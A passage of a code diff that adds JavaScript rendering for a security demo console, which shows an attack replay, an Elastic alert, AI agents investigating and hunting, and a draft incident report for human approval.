+   if(e.kind==="run_started"){if(f.track==="live")v.track="live";if(f.scenario)v.scenario=f.scenario;if(f.shown_from)v.shown=f.shown_from}}
+  if(e.stage==="attack"){
+   if(e.kind==="launched"){p.st="running";p.launch={at:e.at,...f};v.launch=e.at;v.now="attack";if(f.scenario)v.scenario=f.scenario;if(v.detection.st==="waiting")v.detection.st="running"}
+   if(e.kind==="kept"){p.st="done";p.kept={at:e.at,...f};v.kept=p.kept;if(v.detection.st==="waiting")v.detection.st="running"}
+   if(e.kind==="action"&&f.step!=="noted")p.lines.push({at:e.at,...f});
+   if(e.kind==="done"){p.st="done";p.end=f;p.events=f.events}}
+  if(e.stage==="detection"){
+   if(e.kind==="watching"){p.interval=f.interval;p.rule=f.rule}
+   if(e.kind==="alert"){p.st="done";p.alert={at:e.at,...f};v.now="alert"}
+   if(e.kind==="related"&&p.alert&&f.count!=null)p.alert.count=f.count}
+  if(e.stage==="investigation"){
+   if(e.kind==="watching"){p.every=f.every_s;p.source=f.source;p.detail=f.detail}
+   if(e.kind==="pickup"){p.st="running";p.pickup={at:e.at,...f};v.now="investigating"}
+   if(e.kind==="decided")p.decided={at:e.at,...f};
+   if(e.kind==="request")p.req=f.id;
+   if(e.kind==="mode")p.mode=f;
+   if(e.kind==="wait")p.wait=e.state==="running"&&f.text?f.text:null;
+   if(e.kind==="step"){p.steps.push({at:e.at,...f});p.wait=null}
+   if(e.kind==="hop"&&f.hop==="dfir"&&f.result){p.dfir=f.result;p.wait=null;if(f.result==="done"&&p.st==="running")p.st="done"}
+   if(e.kind==="verdict"){p.st="done";p.verdict={at:e.at,...f}}}
+  if(hand){
+   if(e.kind==="hop"){if(!f.result){if(p.st==="waiting")p.st="running";v.now=e.stage}
+    else{if(f.result==="not_run"){p.st="skipped";p.note=f.note;p.why=f.reason}else if(p.st==="running")p.st=f.result==="done"?"done":"failed";v.now="wrapup"}}
+   if(e.kind==="request"){p.req={at:e.at,...f};if(p.st==="waiting")p.st="running";v.now=e.stage}
+   if(e.kind==="step"){const k=p.steps.findIndex(s=>s.n===f.n);const s={at:e.at,state:e.state,...f};if(k<0)p.steps.push(s);else p.steps[k]=s}
+   if(e.kind==="gate")p.gate=f;
+   if(e.kind==="reply"){p.reply={at:e.at,...f};p.st=e.state==="failed"||(f.status&&f.status!=="ok")?"failed":"done";if(p.st==="failed"&&!p.reason)p.reason=f.reason||f.outcome||f.status}}
+  if(e.stage==="report"){
+   if(e.kind==="writing"){p.st="running";v.now="writing"}
+   if(e.kind==="ready"){p.st="done";p.ready={at:e.at,...f};v.now="done"}
+   if(e.kind==="closed"){p.st="done";p.closed={at:e.at,...f};v.now="closed"}}
+ }
+ if(v.now==="ready")v.now=v.kept?"kept":v.investigation.every==null?"starting":"ready";
+ return v;
+}
+
+const NOW={ready:"Ready. The agent is watching Elastic. Nothing has happened yet.",
+ alert:"Elastic has raised an alert.",
+ investigating:"The agent picked up the alert by itself and is investigating.",
+ waiting:"The agent has the first alert. It waits for the alerts to stop, then investigates them together.",
+ hunt:"DFIR-Agent has handed its indicators to ThreatHunter-Agent.",
+ rule:"DFIR-Agent has handed its main finding to Detection-Agent.",
+ wrapup:"The agents have finished. The report is next.",
+ writing:"The report is being written from the agents' records.",
+ done:"The investigation is finished. The report is ready.",
+ closed:"The investigation is finished. No compromise found, so no incident report. A person closes the alert.",
+ starting:"Starting. The agent has not reported in yet.",
+ kept:"Plan B. The attack was replayed earlier. The agent is reading the alert it left in Elastic.",
+ lost:"The console lost contact with its server. Trying again.",
+ notready:"Not ready. A check has failed.",
+ walk:"How the agent got from the alert to its findings, step by step."};
+const CHIP={waiting:"Waiting",running:"Running",done:"Done",failed:"Failed",skipped:"Not run"};
+const ICON={
+ attack:'<rect x="8" y="12" width="56" height="38" rx="4"/><path d="M26 62h20M36 50v12M19 25l8 6-8 6M33 37h12"/>',
+ detection:'<path d="M36 7l22 8v17c0 14-9 24-22 31-13-7-22-17-22-31V15z"/><path d="M36 23v16M36 47v.5"/>',
+ investigation:'<circle cx="31" cy="31" r="17"/><path d="M44 44l17 17M23 28h16M23 35h10"/>',
+ report:'<path d="M18 7h25l13 13v45H18z"/><path d="M43 7v13h13M26 33h20M26 42h20M26 51h12"/>'};
+const mark=k=>`<span class="mark" aria-hidden="true"><svg viewBox="0 0 72 72">${ICON[k]}</svg></span>`;
+const panel=(n,title,st,chip,cap,body,cls)=>`<article class="panel${cls?" "+cls:""}" data-st="${st}"><header><span class="num">${n}</span><h2>${title}</h2><span class="chip">${esc(chip||CHIP[st])}</span></header><p class="cap">${cap}</p><div class="body">${body}</div></article>`;
+const failBox=p=>p.st==="failed"?`<div class="fail"><b>Failed.</b> ${esc(p.reason)}</div>`:"";
+const how=m=>m?(m.how==="live_run"||m.mode==="live"?"live":m.how==="replayed_run"||m.mode==="replayed"?"replayed":"rerun"):"";
+
+const shown={};
+const put=(id,html)=>{if(shown[id]===html)return false;shown[id]=html;document.getElementById(id).innerHTML=html;return true};
+const said={};
+const say=(id,s,cls)=>{const k=s+"|"+(cls??"");if(said[id]===k)return;said[id]=k;const el=document.getElementById(id);if(cls===undefined)el.textContent=s;else el.className=cls};
+const ui={launching:false,refused:"",lost:false,armed:false,armedLaunch:false,scn:null,pick:null,ran:null,view:"run",tab:"alert",step:0,openF:-1,walk:null};
+const scnOf=v=>{const id=v.scenario||ui.ran;return ui.scn&&ui.scn.scenarios.find(s=>s.id===id)||null};
+
+function timeline(v){
+ const d=v.detection,i=v.investigation,r=v.report,m=i.mode,live=v.track==="live";
+ const K=v.kept,t=[K?K.launched_at||K.at:v.launch,d.alert&&(d.alert.raised_at||d.alert.at),i.pickup&&i.pickup.at,(r.ready&&r.ready.at)||(r.closed&&r.closed.at)];
+ const ben=!live&&!!((v.attack.launch||{}).benign);
+ const name=[K?"Attack replayed earlier":live?"Attack started":ben?"Replay launched":"Attack launched","Alert raised","Agent picked it up",r.closed?"Finished":"Report ready"];
+ const next=t.findIndex(x=>!x),h3=how(m);
+ const lab=[K?"at the rehearsal":live?"real attack, real logs":"live",K?"kept, picked up now":"live",h3==="live"?"live model":h3==="replayed"?"replayed":h3?"recorded answers":"investigation"];
+ let h='<div class="tl">';
+ for(let k=0;k<4;k++){
+  const cls=t[k]?"hit":k===next?(v.failed?"bad":"next"):"";
+  h+=`<div class="node ${cls}"><i></i><div><b>${name[k]}</b><span>${t[k]?when(t[k],v.last):k===next&&!v.failed?"waiting":"\u00a0"}</span></div></div>`;
+  if(k<3){const hit=!!(t[k]&&t[k+1]),g=hit&&!(K&&k===1)?gap(t[k],t[k+1]):null;
+   h+=`<div class="seg ${hit?"hit":""}"><em>${g!==null?`<b>${dur(g)}</b> \u00b7 `:""}${esc(lab[k])}</em></div>`}
+ }
+ if(t[0]&&t[3])h+=`<div class="sum"><b>${dur(gap(K?t[2]:t[0],t[3]))}</b><span>${K?"pickup to report":r.closed?"launch to finish":"launch to report"}</span></div>`;
+ return h+"</div>";
+}
+
+function huntResult(v){
+ const rp=v.hunt.reply;if(!rp)return null;
+ const al=v.detection.alert,host=String(al&&al.host||"").toLowerCase();
+ const seen=(rp.seen||[]).map(x=>String(Array.isArray(x)?x[0]:x)),other=host?seen.filter(h=>h.toLowerCase()!==host):seen;
+ const own=host&&seen.length>other.length,ns=rp.not_seen||[],nd=rp.no_data||[];
+ const big=other.length?`${host?"Also seen":"Seen"} on ${pl(other.length,"host")}: ${other.join(", ")}`:host?"Not seen on any other host":"Not seen on any host";
+ const lines=[own&&`Seen on ${al.host} (under investigation).`,ns.length&&`Not seen on ${pl(ns.length,"host")}.`,nd.length&&`No logs from ${pl(nd.length,"host")}: not known there.`].filter(Boolean);
+ return{k:other.length?"bad":nd.length?"warn":"ok",big,lines,seen,other,ns,nd};
+}
+function ruleResult(v){
+ const r=v.rule,rp=r.reply,g=r.gate;if(!rp&&!g)return null;
+ const pass=g?g.state==="passed":null;
+ const big=pass===true?"Rule drafted. It passed its gate.":pass===false?"Rule drafted. It failed its gate.":cap(rp.outcome||rp.status||"Finished");
+ const last=rp&&rp.outcome?cap(String(rp.outcome).split(",").pop().trim())+".":"";
+ const lines=[pass===false&&g.reason,rp&&rp.alerts!=null&&rp.days!=null&&`${pl(rp.alerts,"alert")} in ${pl(rp.days,"day")} of logs.`,pass===null?"":last].filter(Boolean);
+ return{k:pass===true?"ok":pass===false?"warn":"",big,lines};
+}
+const resBox=x=>`<div class="res" data-k="${x.k}"><p class="big">${esc(x.big)}</p>${x.lines.length?`<p>${x.lines.map(esc).join(" ")}</p>`:""}</div>`;
+const lastStep=p=>{const s=p.steps[p.steps.length-1];return s?`<p class="prog"><b>Step ${esc(s.n??p.steps.length)}.</b> ${esc(s.text)}${s.detail?`<small>${esc(s.detail)}</small>`:""}</p>`:""};
+const skipped=p=>{const n=p.note?esc(cap(p.note))+(/[.!?]$/.test(p.note)?"":"."):"";return`<p class="idle">${/^not run/i.test(p.note||"")?n:"Not run."+(n?" "+n:p.why?" Reason: "+esc(String(p.why).replace(/_/g," "))+".":"")}</p>`};
+
+function render(v){
+ const a=v.attack,d=v.detection,i=v.investigation,r=v.report,hu=v.hunt,ru=v.rule,live=v.track==="live",watch=live&&!!ui.scn&&ui.scn.launch===false;
+ const L=a.launch,K=a.kept,red=v.checks.filter(c=>c.ok===false).map(c=>c.name),starting=v.now==="starting";
+ const sc=scnOf(v),walking=ui.view==="walk"&&!!i.pickup;
+ document.body.dataset.track=v.track;
+ document.body.classList.toggle("walking",walking);
+ document.getElementById("walk").hidden=!walking;
+ say("scn",sc?sc.title:"Console");
+ put("pills",`${i.source==="fake"?'<span class="mode test">Stand-in Elastic (test)</span>':""}${v.shown?`<span class="mode test">Finished run, shown again${v.last?" \u00b7 from "+when(v.last,new Date()):""}</span>`:""}<span class="mode${live&&!v.shown?" live":""}">${watch?"Live watch":live?"Live attack":"Recorded attack"}</span>`);
+ put("band",v.launch||K?timeline(v):`<div class="checks">${v.checks.map(c=>`<span class="${c.ok===false?"no":c.ok?"":"unk"}"${c.detail?` title="${esc(c.detail)}"`:""}>${esc(c.name)}</span>`).join("")||"<span class=\"no\">No checks have reported yet</span>"}</div>`);
+ const done=!!(r.ready||r.closed);
+ document.body.classList.toggle("livegoing",live&&!v.shown&&!!v.launch&&!done&&!v.failed);
+ const waitLive=live&&v.now==="investigating"&&!i.decided&&!i.steps.length&&!i.req;
+ say("now",ui.lost?NOW.lost:walking?NOW.walk:(v.now==="ready"||starting)&&red.length?NOW.notready:v.failed&&!done?`A step failed: ${v.failed.stage}. ${v.failed.reason??""}`
+  :v.now==="attack"?`The attacker is running commands on ${(L&&L.host)||"the workstation"}.`:v.now==="ready"&&live?(watch?"Ready. The agent is watching Elastic for the rule's alerts.":"Ready. The agent is watching Elastic. The attack has not started."):waitLive?NOW.waiting:NOW[v.now]);
+ say("nowdot","","dot "+(ui.lost||(v.failed&&!done)||((v.now==="ready"||starting)&&red.length)?"failed":v.now==="done"||v.now==="closed"?"done":v.now==="ready"||starting?"":"running"));
+ put("nowact",walking?'<button class="back" data-close>Back to the run</button>':done?'<button class="go" data-open="alert">Walk through what the agent did</button>':"");
+
+ const redrawn=[];
+ const list=!live&&ui.scn?ui.scn.scenarios:[],chosen=list.find(s=>s.id===ui.pick)||null,busy=ui.launching||starting;
+ const chooser=list.length>1?`<div class="scs" role="radiogroup" aria-label="Scenario">${list.map(s=>`<button class="sc" role="radio" aria-checked="${s.id===ui.pick}" data-sc="${esc(s.id)}"${busy?" disabled":""}><b>${esc(s.title)}</b><span>${esc(s.host)}${s.recorded?" \u00b7 recorded "+esc(s.recorded):""}</span></button>`).join("")}</div>`:"";
+ const line=a=>`<li class="${a.name_source==="process"||a.name_source==="kit"?"sub":""}"><time>${hms(a.at)}</time><b>${esc(a.name)}</b>${a.status?'<i class="tac bad">Failed</i>':a.tactic?`<i class="tac">${esc(tactic(a.tactic))}</i>`:""}${a.cmd?`<code title="${esc(a.cmd)}">${esc(act(a.cmd))}</code>`:""}</li>`;
+ const E=a.end||{},ben=!live&&!!((sc&&sc.benign)||(L&&L.benign)||(!L&&chosen&&chosen.benign));
+ const tally=live?(a.st==="done"?`${E.steps!=null?pl(E.steps,"step")+" run"+(E.failed?`, ${num(E.failed)} failed`:""):"The operation has finished"}${E.duration_s!=null?", in "+dur(E.duration_s):""}`:"Running now. Its logs reach Elastic as they are written.")
+  :a.st==="done"?`${num(a.events)} events sent to Elastic`:L&&L.docs_total?`Sending ${num(L.docs_total)} recorded events to Elastic`:"Sending the recorded events to Elastic";
+ if(put("s1",panel(1,ben||watch?"Activity":"Attack",a.st,K?"Earlier":null,
+  live?(L?`A live operation on ${esc(L.host)}${a.st==="running"?", running now":a.st==="failed"?", stopped early":""}`:watch?"Nothing is launched from this console":"A live operation on the monitored host")
+   :(L||K)?`Recorded on ${esc((L||K).host)}, ${esc((L||K).recorded)}. Replayed at &times;${esc((L||K).factor)}`:ben?"Recorded ordinary work, replayed into Elastic":"A recorded attack, replayed into Elastic",
+  (L?`<p class="stamp">${live?"Started":"Launched"} by the operator at ${hms(L.at)}</p><ol class="feed">${a.lines.map(line).join("")}</ol>${failBox(a)||`<p class="count">${tally}</p>`}`
+   :failBox(a)||(K?`<p class="stamp">Replayed earlier, at ${when(K.launched_at||K.at,v.last)}.</p><p class="idle">Plan B. This run starts from the alert that replay left in Elastic. Nothing is replayed now.</p>${K.events?`<p class="count">${num(K.events)} events were sent to Elastic then</p>`:""}`
+   :watch?`<p class="idle">This console watches. When the rule raises an alert on the monitored host, the investigation starts by itself.</p>${mark("attack")}`
+   :`${chooser}${chosen&&chosen.line?`<p class="scline">${esc(chosen.line)}.</p>`:""}<button class="launch${live?" live":""}${ui.armedLaunch?" armed":""}" id="launch"${busy||red.length?" disabled":""}>${red.length?"Not ready":busy?"Starting":live?(ui.armedLaunch?"Click again to start the real attack":"Start the live attack"):ben?"Replay the recorded activity":"Launch attack simulation"}</button>${red.length?`<div class="fail"><b>Failed check:</b> ${esc(red.join(", "))}.</div>`:ui.refused?`<div class="fail">${esc(ui.refused)}</div>`:starting?'<p class="idle">Waiting for the agent to report that it is watching Elastic.</p>':live?'<p class="idle">Starts the configured live operation. Two clicks.</p>':chooser?"":'<p class="idle">Replays the recorded attack into Elastic. Nothing else is needed.</p>'}${chooser?"":mark("attack")}`)))))redrawn.push("s1");
+
+ const al=d.alert,row=(k,x)=>x?`<dt>${k}</dt><dd>${x}</dd>`:"";
+ const kib=al&&safe(al.kibana),kc=v.checks.find(c=>/kibana/i.test(c.name||"")&&c.ok!==true);
+ put("s2",panel(2,"Detection",d.st,d.st==="running"?"Watching":null,live?"Elastic Security, the rule on the live logs":"Elastic Security, the detection rule",
+  failBox(d)||(al?`<div class="alert"><h3>${esc(al.rule)}</h3><dl>${row("Severity",al.severity&&`<span class="sev">${esc(cap(al.severity))}</span>`)}${row("Host",esc(al.host))}${row("User",esc(al.user))}${row("Raised",when(al.raised_at||al.at,v.last))}${row("Alert ID",al.id&&`<span class="mono" title="${esc(al.id)}">${esc(String(al.id).slice(0,12))}${String(al.id).length>12?"\u2026":""}</span>`)}</dl></div><p class="stamp">${K?"Kept from the rehearsal. ":v.launch?`Raised ${dur(gap(v.launch,al.raised_at||al.at))} after the ${live?"start":"launch"}. `:""}${al.count?`${pl(al.count,"alert")} from this rule${live&&!i.decided?" so far":", one incident"}.`:""}</p>${kib?`<a class="link" target="_blank" rel="noopener" href="${esc(kib)}">Open the alert in Elastic</a>`:kc&&kc.detail?`<p class="why">No link to Elastic: ${esc(kc.detail)}</p>`:""}`
+   :`<p class="idle">${d.st==="running"?(live?"The attack's logs are arriving. ":"Events are arriving. "):""}Elastic checks this rule${d.interval?" every "+esc(d.interval):""}.</p>${mark("detection")}`)));
+
+ const m=i.mode,h3=how(m);
+ const modeLine=m?`<p class="mode2"><b>${h3==="live"?"Run now, with a live model":h3==="replayed"?"Replayed from the agent's recorded run":"Re-run now with the model's recorded answers"}</b><br>${[m.run&&"recorded "+m.run,m.model,m.calls!=null&&m.calls+" model calls",m.cost!=null&&money(m.cost),m.recorded_duration_s!=null&&"took "+dur(+m.recorded_duration_s),h3!=="live"&&m.factor&&(m.factor<1?"steps shown slowed \u00d7"+Math.round(1/m.factor):"shown at \u00d7"+m.factor)].filter(Boolean).map(esc).join(" &middot; ")}</p>`:"";
+ const why=i.verdict&&String(i.verdict.reason??"").replace(/^(Compromise found|No compromise found)\s*[-:.]?\s*/i,"");
+ const dec=i.decided?`<p class="stamp">${i.decided.how==="quiet"?"The alerts stopped. It":i.decided.how==="cap"?"The wait reached its limit. It":"It"} started ${dur(i.decided.after_s)} after the first alert.</p>`:"";
+ if(put("s3",panel(3,"Investigation",i.st,i.st==="waiting"?(starting?"Starting":"Watching"):waitLive?"Waiting":null,"DFIR-Agent reads the host's events in Elastic. IncidentLead-Agent runs the case",
+  failBox(i)||(i.pickup?`<p class="stamp">${K?`Kept alert picked up at ${hms(i.pickup.at)}.`:pick(i,d)} No human input.</p>${waitLive?'<p class="idle">More alerts may follow the first. The agent waits until the rule has been quiet, so it investigates the whole burst once.</p>':""}${dec}
+   ${modeLine}
+   <ol class="feed">${i.steps.filter(s=>s.tool!=="model").map(s=>`<li><span class="tick">&#10003;</span><b>${esc(s.text)}</b>${s.detail?`<small>${esc(s.detail)}</small>`:""}</li>`).join("")}</ol>${i.wait?`<div class="res" data-k="warn"><p>${esc(i.wait)}</p></div>`:""}
+   ${i.verdict?`<div class="verdict" data-k="${esc(i.verdict.kind)}"><p class="big">${esc(VERDICT[i.verdict.kind]||cap(i.verdict.verdict))}</p>${why?`<p>${md(why)}</p>`:""}</div>`:""}`
+   :`<p class="idle">${starting?"Waiting for the agent to start watching Elastic.":`Agent watching Elastic${i.every?", every "+esc(i.every)+" s":""}. It starts by itself when an alert arrives.${i.detail?" "+esc(i.detail):""}`}</p>${mark("investigation")}`))))redrawn.push("s3");
+
+ const hq=hu.req,hr=huntResult(v),inds=hq&&hq.indicators||[];
+ put("s4",panel(4,"Threat hunt",hu.st,null,"ThreatHunter-Agent searches every host",
+  failBox(hu)||(hu.st==="skipped"?skipped(hu):hu.st==="waiting"?'<p class="idle">Starts when DFIR-Agent has indicators to hand over.</p>'
+   :hr?`<p class="sought" title="${esc(inds.map(x=>x[1]).join(", "))}"><b>Searched${hq&&hq.hosts!=null?" "+pl(hq.hosts,"host"):""} for:</b> ${inds.length?inds.map(x=>esc(leaf(x[1]))).join(", "):"DFIR-Agent's indicators"}</p>${resBox(hr)}<button class="more" data-open="hand">See the whole hunt</button>`
+   :`<p class="stamp">${inds.length?pl(inds.length,"indicator")+" from DFIR-Agent":"Handed over by DFIR-Agent"}${hq&&hq.hosts!=null?`, ${pl(hq.hosts,"host")} to search`:""}</p>${inds.length?`<p class="inds">${inds.slice(0,6).map(x=>`<span class="ind" title="${esc(x[1])}"><i>${esc(x[0])}</i>${esc(leaf(x[1]))}</span>`).join("")}</p>`:""}${lastStep(hu)}`),"half"));
+
+ const rq=ru.req,rr=ruleResult(v);
+ put("s5",panel(5,"New rule",ru.st,null,"Detection-Agent drafts it, then tests it",
+  failBox(ru)||(ru.st==="skipped"?skipped(ru):ru.st==="waiting"?'<p class="idle">Starts when DFIR-Agent has a finding to hand over.</p>'
+   :`<p class="stamp">${rq?`${rq.finding!=null?"Finding "+esc(rq.finding)+": ":""}${esc(rq.behaviour||"handed over by DFIR-Agent")}`:"Handed over by DFIR-Agent"}</p>${rr?resBox(rr)+'<button class="more" data-open="hand">See the rule and its tests</button>':lastStep(ru)}`),"half"));
+
+ const rd=r.ready,pdf=rd&&safe(rd.url||"report.pdf");
+ const cl=r.closed;
+ put("s6",panel(6,"Report",r.st,cl?"No report":r.st==="running"?"Writing":null,cl?"No incident, so no post-incident report":"Post-incident report, as a PDF",
+  failBox(r)||(cl?`<p class="stamp">${v.launch?"Finished "+dur(gap(v.launch,cl.at))+" after the "+(live?"start":"launch")+".":"Finished."}</p><div class="res" data-k="ok"><p class="big">No incident report</p><p>${esc(cl.reason||"DFIR-Agent found no compromise. Nothing was handed on and no report was written.")}</p></div>${cl.note?`<p class="idle">${esc(cl.note)}</p>`:""}`
+   :rd?`<p class="stamp">${v.launch?"Ready "+dur(gap(v.launch,rd.at))+" after the "+(live?"start":"launch")+".":K&&i.pickup?"Ready "+dur(gap(i.pickup.at,rd.at))+" after the pickup.":"Ready."}</p>${pdf?`<a class="open" target="_blank" rel="noopener" href="${esc(pdf)}">Open report${rd.pages?" ("+esc(rd.pages)+(rd.pages===1?" page)":" pages)"):""}</a>`:""}
+   <div class="facts">${(rd.facts||[]).slice(0,4).map(f=>`<div><b>${esc(f[0])}</b>${esc(f[1])}</div>`).join("")}</div>
+   <div class="cover"><i></i><div><b>Post-incident report</b><span class="mono">${esc(rd.id)}</span><em>DRAFT, for a person to approve</em><span>${watch?"A live run":live?"A live attack":"A recorded attack, replayed"}</span></div></div>`
+   :`<p class="idle">${r.st==="running"?"Writing the report from the agents' records.":"No report yet. It is written when the agents have finished."}</p>${mark("report")}`)));
+
+ for(const id of redrawn)for(const f of document.querySelectorAll("#"+id+" .feed")){f.scrollTop=f.scrollHeight;f.classList.toggle("scrolled",f.scrollTop>8)}
+
+ const handed=x=>x.st==="skipped"?"not run":x.req&&x.req.mode==="replay"?"its recorded run, replayed":live?"run now":"";
+ put("seeing",`<b>What you are seeing</b>
+  <span>${ben?"Activity: ordinary work, not an attack; ":watch?"Activity: ":"Attack: "}${live?(watch?"whatever raises the rule's alert on the monitored host":"a live operation on the monitored host")+(a.st==="running"?", running now":a.st==="done"?", finished":a.st==="failed"?", stopped early":""):`recorded${L?" on "+esc(L.recorded)+", replayed into Elastic at &times;"+esc(L.factor):K?" on "+esc(K.recorded)+", replayed into Elastic earlier ("+when(K.launched_at||K.at,v.last)+")":", replayed into Elastic"}`}.</span>
+  <span>Detection: the Elastic Security rule, ${K?"which fired on those events then. The alert was kept":watch?"firing on the host's own logs":live?"firing on the attack's own logs":"firing now on those events"}.</span>
+  <span>Investigation: ${h3==="live"?"DFIR-Agent with a live model, run now":h3==="replayed"?"replayed from DFIR-Agent's recorded run":live?"DFIR-Agent with a live model":h3?"re-run now with the model's recorded answers. No model call is made today":"DFIR-Agent's recorded run. No model call is made today"}.</span>
+  <span>Hunt: ${handed(hu)||"ThreatHunter-Agent, from DFIR-Agent's indicators"}.${handed(ru)?" Rule: "+handed(ru)+".":""}</span>
+  <span>Report: ${r.closed?"none. No incident was found":"written now, by code, from the agents' records"}.</span>
+  ${m&&m.elastic_only===true?"<span>Data: every agent read Elastic and nothing else.</span>":""}`);
+ if(walking)walk(v);
+}
+
+const NONE='<span class="none">not in this run\u2019s record</span>';
+const kv=(k,x)=>`<dt>${k}</dt><dd>${x||NONE}</dd>`;
+const kvm=(k,x)=>`<dt>${k}</dt><dd${x?' class="mono"':""}>${x?esc(x):NONE}</dd>`;
+const elastic=(u,words,cls)=>{u=safe(u);return u?`<a class="link${cls?" "+cls:""}" target="_blank" rel="noopener" href="${esc(u)}">${words}</a>`:""};
+const WHY={swept:"No link: the Kibana address may not be shown on screen.",not_cited:"The agent cited no single event for this."};
+const stepKind=s=>s.kind==="tool"?(/^elastic/.test((s.asked||{}).tool||"")?["Elastic","k-elastic"]:["Tool","k-tool"]):s.kind==="model"?["Model","k-model"]:s.kind==="verify"?["Code check","k-verify"]:[cap(s.kind==="gaps"?"not seen":s.kind),""];
+const stepTitle=s=>s.title||((s.asked||{}).tool?cap(String(s.asked.tool).replace(/_/g," ")):cap(s.kind));
+const stepSub=s=>s.kind==="model"?[s.tokens_in!=null&&num(s.tokens_in)+" tokens read",s.tokens_out!=null&&num(s.tokens_out)+" written"].filter(Boolean).join(", "):(s.got&&s.got.count)||(s.asked&&s.asked.args&&Object.values(s.asked.args).filter(x=>typeof x==="string")[0])||"";
+const TABS=[["alert","1. The alert"],["steps","2. Every step"],["findings","3. Findings"],["gaps","4. What it could not see"],["hand","5. Hand-offs"],["attack","6. What the attacker ran"]];
+
+function tabAlert(v,w){
+ const al=v.detection.alert||{},wa=w&&w.alert||{},ev=wa.event||{},g=w&&w.gaps||{},src=w&&w.source||{},win=g.window||src.window||{};
+ const first=w&&(w.steps||[]).find(s=>s.kind==="tool"&&/^elastic/.test((s.asked||{}).tool||""));
+ return `<div class="cols2">
+  <section class="card"><h3>The alert Elastic raised</h3><p class="rule">${esc(al.rule||wa.rule)}</p>
+   <dl class="kv">${kv("Severity",al.severity&&`<span class="sev">${esc(cap(al.severity))}</span>`)}${kv("Host",esc(al.host||ev.host))}${kv("User",esc(al.user||ev.user))}${kv("Raised",al.raised_at||al.at?when(al.raised_at||al.at,v.last):"")}${kv("Alerts from this rule",al.count!=null?num(al.count):"")}</dl>
+   ${elastic(al.kibana,"Open the alert in Elastic")}
+   <h4>The rule's query</h4>${wa.query?`<pre class="q">${esc(wa.query)}</pre>`:`<p>${NONE}</p>`}</section>
+  <section class="card"><h3>The event that matched</h3>
+   <dl class="kv">${kv("Time",ev.time?utc(ev.time):"")}${kv("Host",esc(ev.host))}${kv("User",esc(ev.user))}${kvm("Process",ev.process)}${kvm("Parent",ev.parent)}${kvm("Command line",ev.command_line)}</dl>
+   ${elastic(ev.url,"Open the event in Elastic")}
+   <h3>What the agent was given</h3>
+   ${w?`<dl class="kv">${kv("Alert","the one on the left")}${kv("Read from",g.index||src.index?`<span class="mono">${esc(g.index||src.index)}</span> in Elastic, with a read-only key`:"")}${kv("Host",esc(g.host||src.host))}${kv("Window",win.from&&win.to?`${utc(win.from)} to ${utc(win.to)}`:"")}${kv("Events read",first&&first.got?esc(first.got.count):"")}</dl>${src.only===true?'<p class="okline">Elastic was its only source. The run\u2019s own check confirms it.</p>':""}`:'<p class="none">Written with the report.</p>'}</section></div>`;
+}
+
+function stepDetail(w,k){
+ const s=w.steps[k],a=s.asked||{},g=s.got||{},[lab,cls]=stepKind(s),rows=g.rows||[],n=w.steps.length;
+ const args=a.args&&Object.keys(a.args).length?Object.entries(a.args).map(([x,y])=>x+" = "+(typeof y==="string"?y:JSON.stringify(y))).join("\n"):"";
+ const strs=rows.filter(x=>typeof x==="string"),objs=rows.filter(x=>x&&typeof x==="object");
+ let h=`<header class="dh"><span class="sk ${cls}">${esc(lab)}</span><h3>${esc(stepTitle(s))}</h3><span class="nav"><button data-step="${k-1}"${k?"":" disabled"}>Previous</button><span>Step ${k+1} of ${n}</span><button data-step="${k+1}"${k<n-1?"":" disabled"}>Next</button></span></header>`;
+ const meta=[s.took_s!=null&&"Took "+(s.took_s<1?"under 1 s":dur(s.took_s)),s.tokens_in!=null&&num(s.tokens_in)+" tokens read",s.tokens_out!=null&&num(s.tokens_out)+" written",a.tool&&"tool: "+a.tool].filter(Boolean);
+ if(meta.length)h+=`<p class="meta">${meta.map(esc).join(" \u00b7 ")}</p>`;
+ if(s.kind==="tool"&&(a.query||args))h+=`<h4>What it asked</h4><pre class="q">${esc(a.query||args)}</pre>`;
+ if(g.count||rows.length){h+=`<h4>What came back</h4><p class="cnt">${esc(g.count)}</p>`;
+  if(objs.length)h+=`<ol class="rows">${objs.map(r=>`<li><time>${r.time?esc(String(r.time).replace("T"," ").replace(/\.\d+/,"").replace(/Z|\+00:00/," UTC")):""}</time><span>${esc(r.text||r.summary||r.message||"")}</span>${elastic(r.url,"Open in Elastic","sm")||(r._id?`<span class="note" title="${esc(r._id)}">no link</span>`:"")}</li>`).join("")}</ol>`;
+  if(strs.length)h+=`<pre class="out">${esc(strs.join("\n").replace(/[\u00ab\u00bb]/g,""))}</pre><p class="note">The first ${pl(strs.length,"line")} of what the tool returned.</p>`}
+ if(s.said&&s.said.text)h+=`<h4>${s.kind==="report"?"How the report begins":"What the model wrote"}</h4><div class="said">${md(s.said.text)}${s.said.cut?" \u2026":""}</div>${s.said.cut?'<p class="note">The opening of its answer. The whole answer is in the run\u2019s record.</p>':""}`;
+ else if(s.kind==="model")h+=`<p class="none">${s.called?"It asked for a tool: "+esc(s.called)+".":"No text was recorded at this step: the model read the results and asked for the next one."}</p>`;
+ if(s.kind==="gaps")h+='<p>Code counted what Elastic held for each kind of evidence the investigation needs.</p><p><button class="more" data-tab="gaps">Open \u201cWhat it could not see\u201d</button></p>';
+ return h;
+}
+function tabSteps(v,w){
+ const S=w.steps||[];if(!S.length)return '<p class="none">This run\u2019s record holds no steps.</p>';
+ const k=Math.min(Math.max(ui.step,0),S.length-1);
+ return `<div class="md"><ol class="slist keep">${S.map((s,j)=>{const[lab,cls]=stepKind(s);return `<li><button class="srow${s.kind==="model"&&!(s.said&&s.said.text)?" dim":""}" data-step="${j}" aria-current="${j===k}"><span class="sn">${esc(s.n??j+1)}</span><span class="sk ${cls}">${esc(lab)}</span><span><b>${esc(stepTitle(s))}</b><small>${esc(stepSub(s))}</small></span></button></li>`}).join("")}</ol><section class="sdet">${stepDetail(w,k)}</section></div>`;
+}
+function tabFindings(v,w){
+ const F=w.findings||[],vd=v.investigation.verdict,why=vd&&String(vd.reason??"").replace(/^(Compromise found|No compromise found)\s*[-:.]?\s*/i,"");
+ const top=why?`<section class="card vfull" data-k="${esc(vd.kind)}"><h3>DFIR-Agent\u2019s verdict: ${esc(VERDICT[vd.kind]||cap(vd.verdict))}</h3><p>${md(why)}</p></section>`:"";
+ if(!F.length)return top?`<div class="flist keep">${top}<p class="none">This run\u2019s record holds no findings.</p></div>`:'<p class="none">This run\u2019s record holds no findings.</p>';
+ return `<div class="flist keep">${top}${F.map((f,k)=>{const d=f.doc||{},n=(d.ids||[]).length;
+  return `<article class="fi${ui.openF===k?" open":""}" data-f="${k}"><span class="fn">${esc(f.n??k+1)}</span>
